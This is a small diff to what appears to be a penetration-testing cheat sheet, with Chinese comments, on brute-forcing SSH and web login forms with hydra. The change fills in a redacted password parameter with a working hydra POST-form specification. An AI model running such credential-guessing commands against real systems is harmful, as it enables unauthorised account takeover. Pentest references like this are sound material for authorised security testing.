@@ -56,7 +56,7 @@ hydra -C creds.txt ssh://target
 ```bash
 # POST 表单爆破
 hydra -l admin -P passwords.txt target http-post-form \
-  "/login:username=^USER^&password=<REDACTED>"
+  "/login:username=^USER^&password=^PASS^:F=incorrect"
 
 # GET 表单爆破
 hydra -l admin -P passwords.txt target http-get-form \
